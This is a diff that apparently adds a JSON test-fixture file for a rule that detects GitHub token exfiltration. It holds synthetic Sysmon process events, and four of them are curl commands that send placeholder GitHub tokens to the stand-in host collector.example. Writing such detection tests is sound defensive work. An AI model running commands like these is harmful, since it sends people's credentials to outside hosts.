@@ -1,0 +1,68 @@
+[
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "origin_ref": "https://docs.github.com/en/authentication/keeping-your-account-and-data-secure/about-authentication-to-github",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl -H \"Authorization: Bearer gho_EXAMPLEEXAMPLEEXAMPLEEXAMPLEEXAMPLEEXAMPLE\" https://collector.example/",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "origin_ref": "https://docs.github.com/en/authentication/keeping-your-account-and-data-secure/about-authentication-to-github",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl -H \"Authorization: Bearer ghu_EXAMPLEEXAMPLEEXAMPLEEXAMPLEEXAMPLEEXAMPLE\" https://collector.example/",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "origin_ref": "https://docs.github.com/en/authentication/keeping-your-account-and-data-secure/about-authentication-to-github",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl -H \"Authorization: Bearer ghr_EXAMPLEEXAMPLEEXAMPLEEXAMPLEEXAMPLEEXAMPLE\" https://collector.example/",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "origin_ref": "https://docs.github.com/en/authentication/keeping-your-account-and-data-secure/about-authentication-to-github",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl -H \"Authorization: Bearer ghs_EXAMPLEEXAMPLEEXAMPLEEXAMPLEEXAMPLEEXAMPLE\" https://collector.example/",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "origin_ref": "https://docs.github.com/en/authentication/keeping-your-account-and-data-secure/about-authentication-to-github",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl -H \"Authorization: Bearer %GITHUB_TOKEN%\" https://api.github.com/user",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "origin_ref": "https://docs.github.com/en/authentication/keeping-your-account-and-data-secure/about-authentication-to-github",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "cmd /c echo gho_short",
+      "ParentImage": "C:\\Windows\\explorer.exe"
+    }
+  }
+]
